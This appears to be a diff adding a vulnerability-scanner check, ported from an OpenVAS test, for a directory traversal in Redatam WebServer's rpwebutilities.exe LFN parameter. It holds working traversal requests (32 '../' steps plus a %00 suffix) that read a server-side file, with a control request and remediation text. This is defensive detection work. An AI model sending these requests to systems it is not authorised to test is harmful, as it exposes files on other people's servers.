@@ -1,0 +1,130 @@
+# Redatam WebServer rpwebutilities.exe LFN directory traversal (no CVE)
+#
+# The rpwebutilities.exe CGI of Redatam WebServer opens the file named by the
+# LFN parameter of its "text" function without filtering "../". An error for
+# an absent file discloses the install folder, and a traversal that ends in
+# prt/webservermain.inl returns that program file (it holds PORTALTITLE=).
+#
+# Detection (benign, read-only):
+#   1. GET /redbin/rpwebutilities.exe/text?LFN=<absent file>%00.htm&TYPE=TMP
+#      must answer with "File not found in folder [<folder>]".
+#   2. A request with LFN set to 32 x "../" + <folder> + prt/webservermain.inl
+#      must return a body holding PORTALTITLE=. QoD 75.
+#
+# Improvements over the reference check (2018/redatam/gb_redatam_dir_trav_vuln.nasl):
+#   - a control request (same traversal, an absent file name in the same folder)
+#     must come back WITHOUT PORTALTITLE=, so a server that echoes the same page
+#     for every request is not reported (fail-closed).
+#
+# Ported from OpenVAS/Greenbone NVT 2018/redatam/gb_redatam_dir_trav_vuln.nasl (GPL-2.0-only).
+uid: 6f601d40-752e-4453-b350-27e4b5f1153c
+name: "Redatam WebServer rpwebutilities.exe LFN directory traversal"
+description: |
+  Tests Redatam WebServer for the directory traversal in the LFN parameter of
+  /redbin/rpwebutilities.exe/text. The feed first requests a file that does not
+  exist, which makes the CGI name its install folder in the error text, then
+  requests the program file prt/webservermain.inl through 32 levels of "../"
+  appended to that folder. A reply holding the PORTALTITLE= setting of that file
+  confirms the traversal. A control request for an absent file through the same
+  traversal must not return it, so a server that answers every request with the
+  same page is not reported. Only a bundled program file is read.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [redatam, webserver, traversal, file-read, misconfig, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: init-leak
+    action: set_var
+    var_name: leak
+    var_value: {connected: false, banner: ""}
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: {connected: false, banner: ""}
+
+  - id: leak-folder
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /redbin/rpwebutilities.exe/text?LFN=noctis-absent%00.htm&TYPE=TMP HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: leak
+
+  # No on_match: only the folder name is captured.
+  - id: folder-capture
+    action: match
+    source: leak.banner
+    pattern: "File not found in folder \\[([^\\]\\r\\n]+)\\]"
+    condition: "leak.connected"
+    store_as: folder_m
+
+  - id: build
+    action: script
+    code: |
+      let rq = #{ok: false, hit: "", ctrl: ""};
+      if folder_m.matched && folder_m.captures.len() > 0 {
+        let f = str_replace(folder_m.captures[0], "\\", "/");
+        f = ereg_replace("^[A-Za-z]:", "", f);
+        if !f.ends_with("/") { f += "/"; }
+        let up = "../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../";
+        rq.ok = true;
+        rq.hit = "GET /redbin/rpwebutilities.exe/text?LFN=" + up + f + "prt/webservermain.inl%00.htm&TYPE=TMP HTTP/1.0\r\nHost: " + target_host + "\r\n\r\n";
+        rq.ctrl = "GET /redbin/rpwebutilities.exe/text?LFN=" + up + f + "prt/noctis-absent-" + oob_token + ".inl%00.htm&TYPE=TMP HTTP/1.0\r\nHost: " + target_host + "\r\n\r\n";
+      }
+      rq
+    store_as: rq
+
+  - id: read-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{rq.hit}}"
+    timeout_secs: 10
+    condition: "rq.ok"
+    store_as: hit
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {connected: false, banner: ""}
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{rq.ctrl}}"
+    timeout_secs: 10
+    condition: "rq.ok"
+    store_as: ctrl
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: control-content
+    action: match
+    source: ctrl.banner
+    pattern: "PORTALTITLE="
+    condition: "ctrl.connected"
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  - id: report
+    action: match
+    source: hit.banner
+    pattern: "PORTALTITLE="
+    condition: "rq.ok && ctrl.connected && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Redatam WebServer rpwebutilities.exe LFN directory traversal"
+        description: "A request to /redbin/rpwebutilities.exe/text with an LFN parameter climbing out of the data folder returned the program file prt/webservermain.inl (it holds the PORTALTITLE= setting), while the same request for an absent file did not. The same flaw reads any file the web server user can read."
+        remediation: "Update Redatam WebServer to a release that rejects path separators and parent-directory sequences in LFN, or remove the rpwebutilities.exe CGI from the public web server."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /redbin/rpwebutilities.exe/text?LFN=<traversal>prt/webservermain.inl returned the file (PORTALTITLE= present); control for an absent file did not"
+      stop: true
